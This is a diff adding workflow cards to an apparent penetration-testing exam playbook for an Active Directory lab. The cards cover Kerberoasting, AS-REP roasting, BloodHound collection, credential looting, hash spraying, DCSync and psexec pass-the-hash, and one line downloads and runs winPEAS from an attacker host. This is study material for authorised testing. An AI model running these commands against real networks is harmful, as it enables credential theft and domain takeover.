@@ -21198,9 +21198,218 @@
   ]
  },
  {
+  "id": "v4-ad-state",
+  "phase": "AD Set: Windows Post-Exploitation",
+  "priority": 1,
+  "kind": "check",
+  "env": "either",
+  "workflow": true,
+  "title": "Which state am I in? — local or domain, user or admin",
+  "description": "Everything after a foothold on the AD set depends on two questions: is this account LOCAL to the box or a DOMAIN account, and is it a plain user or an admin here. Four states, four different next cards. Answer it in one minute before doing anything else.",
+  "objective": "Name the state you are in on this host - local user, domain user, local admin, or domain admin - and go to the card for that state.",
+  "commands": [
+   {
+    "cmd": "whoami /all",
+    "explanation": "Step one, on the box. The USER line says the account (BOX\\\\name is LOCAL, DOMAIN\\\\name is DOMAIN). GROUP INFORMATION says admin or not: BUILTIN\\\\Administrators with Mandatory Label\\\\High means admin here; Medium means an admin token you still have to elevate (UAC). PRIVILEGES: SeImpersonatePrivilege is a straight line to SYSTEM"
+   },
+   {
+    "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'",
+    "explanation": "Step two, from Kali, the same answer without a shell: [+] alone is a valid DOMAIN user; [+] with (Pwn3d!) is local admin on this host"
+   },
+   {
+    "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' --local-auth",
+    "explanation": "The LOCAL account form. [+] here and not above means the account exists only on this box - its hash sprays with --local-auth, never without"
+   },
+   {
+    "cmd": "net user '<USER>' /domain & net group \"Domain Admins\" /domain",
+    "explanation": "Step three, domain accounts only: which groups, and is anyone you hold in Domain Admins. The second line is the takeover check"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nxc winrm $IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'",
+    "explanation": "Not admin but in Remote Management Users: (Pwn3d!) here with no SMB admin means an evil-winrm shell in the user's own context - the low-privilege card, not the admin one"
+   },
+   {
+    "cmd": "nxc rdp $IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'",
+    "explanation": "Remote Desktop Users: a desktop session for the user, same state as above"
+   },
+   {
+    "cmd": "whoami /priv | findstr /i \"SeImpersonate SeAssignPrimary SeBackup SeRestore SeDebug\"",
+    "explanation": "A user with any of these is one tool away from SYSTEM - go to Windows Privilege Escalation before looting as a user",
+    "env": "windows"
+   },
+   {
+    "cmd": "nltest /dsgetdc:'<DOMAIN>' & systeminfo | findstr /i \"domain\"",
+    "explanation": "Is this box even domain-joined, and which DC does it answer to. WORKGROUP means the standalone post-exploitation card",
+    "env": "windows"
+   }
+  ],
+  "expected": "whoami /all names the account with its machine or domain prefix, lists its groups with the integrity label, and lists its privileges. nxc prints [+] for a valid login and appends (Pwn3d!) when the account is a local admin on that host.",
+  "interpretation": "Four states and one next card each.\n\nLOCAL USER (BOX\\\\name, no Administrators, no (Pwn3d!)): the box is the only thing this account reaches. Loot what a user can read, then Windows Privilege Escalation. Card: low-privilege user.\n\nDOMAIN USER (DOMAIN\\\\name, [+] without Pwn3d!): the account reaches the whole domain even if it reaches nothing more on this box. Kerberoast, BloodHound and the spray come first, privesc on this host second. Card: low-privilege user, domain half.\n\nLOCAL ADMIN (Pwn3d!, or Administrators at High integrity): SYSTEM shell, flag, dump every store, spray every hash. Card: local admin.\n\nDOMAIN ADMIN (the account, or a hash you dumped, is in Domain Admins or works on the DC): stop looting this box. Card: domain takeover.\n\nMedium-integrity admin: you ARE admin and still cannot read the SAM. That is UAC, not a missing privilege - psexec from Kali with the same credential gives SYSTEM straight away, or fodhelper on the box.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Low-privilege user, local or domain - record it in Evidence and go to the low-privilege card.",
+    "next": "v4-ad-lowpriv"
+   },
+   {
+    "set": "done_find",
+    "when": "Local admin on this host - record it and go to the local admin card: SYSTEM, flag, dump, spray.",
+    "next": "v3-sa-postwin"
+   },
+   {
+    "set": "done_find",
+    "when": "Domain admin, or a credential that works on the DC - record it and go straight to domain takeover.",
+    "next": "v4-ad-takeover"
+   },
+   {
+    "set": "done_none",
+    "when": "The credential does not authenticate to this host at all - COMPLETE here; check the account on the other hosts with the spray loop.",
+    "next": "v3-ad-newcred-loop"
+   },
+   {
+    "set": "working",
+    "when": "Still working through it. Stay on this until it resolves one way or the other."
+   },
+   {
+    "set": "blocked",
+    "when": "Something is missing - note what it is, and come back when you have it."
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v4-ad-lowpriv",
+    "title": "Low-privilege user — loot what you can, then escalate",
+    "why": "local or domain user"
+   },
+   {
+    "id": "v3-sa-postwin",
+    "title": "Local admin on this host — SYSTEM, flag, dump, spray",
+    "why": "local admin"
+   },
+   {
+    "id": "v4-ad-takeover",
+    "title": "Domain admin — take the domain and every proof",
+    "why": "domain admin"
+   }
+  ],
+  "tools": [
+   "netexec"
+  ],
+  "links": []
+ },
+ {
+  "id": "v4-ad-lowpriv",
+  "phase": "AD Set: Windows Post-Exploitation",
+  "priority": 2,
+  "kind": "check",
+  "env": "either",
+  "workflow": true,
+  "title": "Low-privilege user — loot what you can, then escalate",
+  "description": "A plain user, local or domain. Two halves: what a user can read on this box right now, and - for a DOMAIN user - what the account reaches across the domain before you spend time escalating here. A domain user's value is usually in the domain, not on this box.",
+  "objective": "Take everything a user can take from this host and, if the account is a domain account, from the domain, then escalate on this host with the leads that produced.",
+  "commands": [
+   {
+    "cmd": "type C:\\\\Users\\\\'<USER>'\\\\Desktop\\\\local.txt & whoami & hostname & ipconfig",
+    "explanation": "Step one: local.txt scores now, as a user. Screenshot with whoami, hostname and the IP in one frame"
+   },
+   {
+    "cmd": "cmdkey /list & dir /s /b C:\\\\Users\\\\*.txt C:\\\\Users\\\\*.xml C:\\\\Users\\\\*.kdbx C:\\\\Users\\\\*.config C:\\\\Users\\\\*.ps1 2>nul | findstr /v AppData",
+    "explanation": "Step two: what a user can read. Saved credentials, notes, configs, KeePass files and scripts in every profile you can open. This is where the next account is written down"
+   },
+   {
+    "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerb.txt",
+    "explanation": "Step three, DOMAIN user only: Kerberoast every service account. Runs from Kali, needs nothing on the box. Crack with hashcat -m 13100"
+   },
+   {
+    "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c All --zip",
+    "explanation": "Step four, DOMAIN user only: collect as this user, Mark as Owned, Shortest Path from Owned Principals. The path to DA often starts at a plain user"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "whoami /priv",
+    "explanation": "SeImpersonatePrivilege (service accounts, IIS, MSSQL): PrintSpoofer or GodPotato gives SYSTEM in one command - go to Windows Privilege Escalation now",
+    "env": "windows"
+   },
+   {
+    "cmd": "nxc smb $SUBNET -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
+    "explanation": "DOMAIN user: a user with no rights here can be local admin on the next host. Spray the account across the set before escalating anywhere"
+   },
+   {
+    "cmd": "nxc smb $DC_IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --shares -M spider_plus",
+    "explanation": "DOMAIN user: SYSVOL, NETLOGON and every share the account can read, indexed. Scripts and GPP files there hold passwords"
+   },
+   {
+    "cmd": "impacket-GetNPUsers '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -format hashcat",
+    "explanation": "DOMAIN user: AS-REP roast every account without pre-auth, now that you can list users. hashcat -m 18200"
+   },
+   {
+    "cmd": "powershell -ep bypass -c \"iwr http://<KALI_IP>/winPEASx64.exe -o C:\\\\Users\\\\Public\\\\wp.exe; C:\\\\Users\\\\Public\\\\wp.exe quiet\"",
+    "explanation": "Then escalate here: winPEAS as the user, read it against the Windows Privilege Escalation tab. Services, scheduled tasks, AlwaysInstallElevated, unquoted paths",
+    "env": "windows"
+   },
+   {
+    "cmd": "evil-winrm -i $IP -u '<USER>' -p '<PASS>'",
+    "explanation": "A proper shell for a user in Remote Management Users, with upload and download built in - better than a reverse shell for the loot steps above"
+   }
+  ],
+  "expected": "local.txt prints as the user. cmdkey lists stored targets or says none. GetUserSPNs prints one $krb5tgs$ line per service account, or 'No entries found'. bloodhound-python writes a zip of JSON files. The spray prints [+] per host the account is valid on, (Pwn3d!) where it is admin.",
+  "interpretation": "Order matters by what the account IS. A LOCAL user has one host: flag, read what you can, then privesc on that host - nothing else exists for it. A DOMAIN user has the whole set: before escalating here, Kerberoast, roast, spray and collect, because the fastest route to admin on this box is often a different account that is already admin, and the fastest route to the DC is often not through this box at all. Then come back and escalate here with winPEAS and the privesc tab, and when you are admin, the local admin card takes over.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A Kerberoast hash cracked, a stored credential found, or the spray hit another host - record it in Evidence and run the new-credential loop.",
+    "next": "v3-ad-newcred-loop"
+   },
+   {
+    "set": "done_find",
+    "when": "Nothing new from the user half, but a privesc lead (SeImpersonate, a service, a task) - record it and go to Windows Privilege Escalation.",
+    "next": "v3-wpe-0"
+   },
+   {
+    "set": "done_none",
+    "when": "local.txt taken, nothing readable, no roastable accounts, no spray hits and no privesc lead - COMPLETE; this box waits for a credential from elsewhere."
+   },
+   {
+    "set": "working",
+    "when": "Still working through it. Stay on this until it resolves one way or the other."
+   },
+   {
+    "set": "blocked",
+    "when": "Something is missing - note what it is, and come back when you have it."
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v4-ad-state",
+    "title": "Which state am I in?",
+    "why": "back to the gauge"
+   },
+   {
+    "id": "v3-sa-postwin",
+    "title": "Local admin on this host",
+    "why": "once you are admin here"
+   },
+   {
+    "id": "v3-ad-3",
+    "title": "Kerberoasting",
+    "why": "the full Kerberoast card"
+   }
+  ],
+  "tools": [
+   "impacket-GetUserSPNs",
+   "bloodhound-python",
+   "netexec",
+   "evil-winrm"
+  ],
+  "links": []
+ },
+ {
   "id": "v3-sa-postwin",
   "phase": "AD Set: Windows Post-Exploitation",
-  "title": "Windows post-exploit — shell, flag, dump, spray, move on",
+  "title": "Local admin on this host — SYSTEM, flag, dump, spray",
   "description": "On the AD set you arrive with a credential, not a shell. Shell, flag, dump every store, then every hash goes across the set and at the DC before you touch the next box. A domain user is DOMAIN/user; the ./ form is for LOCAL accounts only.",
   "commands": [
    {
@@ -21329,6 +21538,11 @@
   "install": "mimikatz is not on the target - transfer mimikatz.exe yourself from /usr/share/windows-resources/mimikatz. The primary route needs nothing on the target at all.",
   "seeAlso": [
    {
+    "id": "v4-ad-state",
+    "title": "Which state am I in?",
+    "why": "back to the gauge if psexec is refused - you may be a user here, not an admin"
+   },
+   {
     "id": "v3-sa-postwin-standalone",
     "title": "Windows post-exploit — dump local creds & check for AD",
     "why": "the standalone version, without the domain checks"
@@ -21337,9 +21551,113 @@
     "id": "v3-adx-7",
     "title": "Mimikatz reference commands",
     "why": "every mimikatz module in one place, with the syntax"
+   },
+   {
+    "id": "v4-ad-takeover",
+    "title": "Domain admin — take the domain and every proof",
+    "why": "the moment a dumped hash works on the DC"
    }
   ],
-  "workflow": true
+  "workflow": true,
+  "priority": 3
+ },
+ {
+  "id": "v4-ad-takeover",
+  "phase": "AD Set: Windows Post-Exploitation",
+  "priority": 4,
+  "kind": "check",
+  "env": "either",
+  "workflow": true,
+  "title": "Domain admin — take the domain and every proof",
+  "description": "You hold a Domain Admin credential, or a hash that works on the DC. Nothing on this box matters any more. In this order: proof on the DC, the whole domain's hashes, then proof.txt on every host in the set you have not already taken, then the write-up material while the shells are still open.",
+  "objective": "Convert domain admin into every point the AD set carries: proof.txt on the DC and on each member, secretsdump of the domain, and the evidence for all of it.",
+  "commands": [
+   {
+    "cmd": "impacket-psexec '<DOMAIN>'/'<USER>':'<PASS>'@$DC_IP",
+    "explanation": "Step one: a SYSTEM shell on the DC. -hashes :'<NTHASH>' in place of the password if that is what you hold"
+   },
+   {
+    "cmd": "type C:\\\\Users\\\\Administrator\\\\Desktop\\\\proof.txt & whoami & hostname & ipconfig",
+    "explanation": "Step two, in that shell, before anything else: the DC proof with whoami, hostname and the IP in one frame. This is the 20-point screenshot"
+   },
+   {
+    "cmd": "impacket-secretsdump '<DOMAIN>'/'<USER>':'<PASS>'@$DC_IP",
+    "explanation": "Step three: every hash in the domain - DCSync from Kali, nothing written on the DC. Administrator's NT hash and krbtgt both come out of this"
+   },
+   {
+    "cmd": "nxc smb $SUBNET -u Administrator -H '<NTHASH>' -d '<DOMAIN>' --continue-on-success",
+    "explanation": "Step four: the domain Administrator hash across the whole set. Every (Pwn3d!) is a host whose proof.txt you can now take"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "impacket-psexec '<DOMAIN>'/Administrator@'<NEXT_IP>' -hashes :'<NTHASH>'",
+    "explanation": "Each remaining member server: SYSTEM shell with the hash, then its proof.txt and local.txt the same way. Set the IP per host"
+   },
+   {
+    "cmd": "impacket-psexec -k -no-pass '<DOMAIN>'/Administrator@'<DC_HOST>'.'<DOMAIN>'",
+    "explanation": "If NTLM is refused anywhere, a ticket instead: see Golden & Silver Tickets for making one from the krbtgt hash. Needs the DC's FQDN in /etc/hosts"
+   },
+   {
+    "cmd": "net group \"Domain Admins\" /domain & net user /domain",
+    "explanation": "For the report: the DA membership and user list as you found them. Change nothing - adding yourself to Domain Admins is not needed and reads badly",
+    "env": "windows"
+   },
+   {
+    "cmd": "dir /s /b C:\\\\Users\\\\*local.txt C:\\\\Users\\\\*proof.txt 2>nul",
+    "explanation": "On every host you take: find both flags rather than assuming the paths",
+    "env": "windows"
+   }
+  ],
+  "expected": "psexec prints 'Found writable share ADMIN$' then a C:\\\\Windows\\\\system32 prompt as NT AUTHORITY\\\\SYSTEM. secretsdump prints the NTDS section with one user:rid:lm:nt line per account, krbtgt among them. The spray prints (Pwn3d!) beside every host.",
+  "interpretation": "Order by what a revert costs: the DC proof first, because the screenshot is the points and a revert would take the shell with it. Then DCSync, because the Administrator hash and krbtgt from it are what take every other host without a password. Then each member server's proof and local flags with that hash. Only then stop and write: screenshots with whoami, hostname and IP in frame on each host, the chain of credentials that got here, and every failed path. The AD set scores per machine, so a DC you own with a member you never took is 20 points short.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "DC proof.txt captured, domain dumped, every member's proof and local flags taken. Record all of it in Evidence - the AD set is complete; back to the standalones.",
+    "next": "v3-sa-27p"
+   },
+   {
+    "set": "done_none",
+    "when": "The credential is not domain admin after all - the DC refuses it and it is in no admin group. COMPLETE here; back to the state gauge with what you actually hold.",
+    "next": "v4-ad-state"
+   },
+   {
+    "set": "review",
+    "when": "DC taken but a member refuses the Administrator hash - a local Administrator with a different password, or NTLM disabled. Try the account that was local admin there, or a ticket. Come back after."
+   },
+   {
+    "set": "working",
+    "when": "Still working through it. Stay on this until it resolves one way or the other."
+   },
+   {
+    "set": "blocked",
+    "when": "Something is missing - note what it is, and come back when you have it."
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v3-ad-14",
+    "title": "DCSync — dump all domain hashes",
+    "why": "the full secretsdump options"
+   },
+   {
+    "id": "v3-ad-15",
+    "title": "Golden & Silver Tickets",
+    "why": "a ticket when NTLM is refused"
+   },
+   {
+    "id": "v4-ad-14-proof",
+    "title": "Capture this host's proof before moving on",
+    "why": "the flag checklist per host"
+   }
+  ],
+  "tools": [
+   "impacket-psexec",
+   "impacket-secretsdump",
+   "netexec"
+  ],
+  "links": []
  },
  {
   "id": "v3-ad-7",
